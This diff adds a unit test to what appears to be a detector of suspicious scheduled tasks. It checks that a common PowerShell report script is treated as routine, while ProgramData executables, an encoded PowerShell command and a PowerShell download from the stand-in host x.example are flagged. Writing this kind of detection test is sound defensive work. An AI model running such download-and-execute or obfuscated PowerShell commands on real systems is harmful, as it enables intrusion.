@@ -724,6 +724,23 @@ class Test(unittest.TestCase):
             d.sysmon(r)
         self.assertEqual([h for h, k in d.cases.items() if "outside" in k.signs], ["M3"])
 
+    def test_a_task_with_a_tool_others_use_too_is_everyday_work(self):
+        def signs(command):
+            d = defender(None)
+            d.by_name = {"m%d" % i: "M%d" % i for i in range(5)}
+            d.hosts = {h: {"id": h, "hostname": h.lower(), "role": "workstation"} for h in d.by_name.values()}
+            line = lambda i, c: dict(host="m%d" % i, event_id=4698, subject_user="ann", task_name="\\T", command=c, timestamp="2026-11-12T01:00:00Z")
+            lines = [line(i, "powershell.exe -File C:\\Scripts\\report.ps1") for i in range(4)] + [line(4, command)]
+            for see in (d.meet, d.security):
+                for r in lines:
+                    see(r)
+            d.decide()
+            self.assertEqual(d.done, {})
+            return set(d.cases["M4"].signs)
+        self.assertEqual(signs("powershell.exe -File C:\\Scripts\\other.ps1"), {"ordinary task"})
+        for his in ("C:\\ProgramData\\u.exe", "powershell.exe -File C:\\ProgramData\\u.ps1", "powershell.exe -enc aQBlAHgA", "powershell.exe iwr https://x.example/a"):
+            self.assertEqual(signs(his), {"task"}, his)
+
     def test_a_sign_on_many_machines_stops_counting(self):
         d = defender({"options": list(range(1, 60)), "why": ""})
         d.by_name = {"m%d" % i: "M%d" % i for i in range(9)}
